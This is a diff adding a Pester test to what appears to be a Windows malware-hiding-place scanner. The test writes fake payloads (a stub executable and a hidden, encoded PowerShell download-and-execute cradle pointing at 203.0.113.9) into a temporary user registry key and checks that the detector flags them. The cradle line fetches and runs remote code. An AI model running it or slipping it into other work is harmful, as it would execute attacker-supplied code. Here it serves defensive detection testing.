@@ -714,3 +714,23 @@ Describe 'Hiding places: the review of the Windows 10 and Windows 11 detections 
         $acc | Should -Not -Contain 'livecaptions.exe'
     }
 }
+
+Describe 'The registry walk hands the payload test only what can hold a payload (1.26.0)' -Tag 'Windows' -Skip:(-not $script:OnWindows) {
+    It 'flags a program, a script and a list that holds one in a key of the user, and passes data too small to hold one' {
+        $sub = 'Software\PalisadeTest-' + [guid]::NewGuid().ToString('N')
+        $k = [Microsoft.Win32.Registry]::CurrentUser.CreateSubKey($sub)
+        try {
+            $cradle = 'powershell -nop -w hidden -enc ' + ('A' * 300) + '; IEX (New-Object Net.WebClient).DownloadString(''http://203.0.113.9/a'')'
+            $k.SetValue('Pe', [byte[]](New-TestPe 512), [Microsoft.Win32.RegistryValueKind]::Binary)
+            $k.SetValue('Small', [byte[]](New-TestPe 511), [Microsoft.Win32.RegistryValueKind]::Binary)
+            $k.SetValue('Script', $cradle, [Microsoft.Win32.RegistryValueKind]::String)
+            $k.SetValue('Expand', $cradle, [Microsoft.Win32.RegistryValueKind]::ExpandString)
+            $k.SetValue('List', [string[]]@('a', $cradle), [Microsoft.Win32.RegistryValueKind]::MultiString)
+            $k.SetValue('Short', 'powershell -nop -w hidden -enc AAAA', [Microsoft.Win32.RegistryValueKind]::String)
+            $items = @(Get-PlHideRegistry | Where-Object { [string]$_.Location -like ('HKCU\' + $sub + ' *') })
+            (@($items | ForEach-Object { [string]$_.Name } | Sort-Object) -join ',') | Should -BeExactly 'Expand,List,Pe,Script'
+            foreach ($i in $items) { [string]$i.Severity | Should -BeExactly 'High' -Because ([string]$i.Name) }
+        }
+        finally { $k.Close(); [Microsoft.Win32.Registry]::CurrentUser.DeleteSubKeyTree($sub, $false) }
+    }
+}
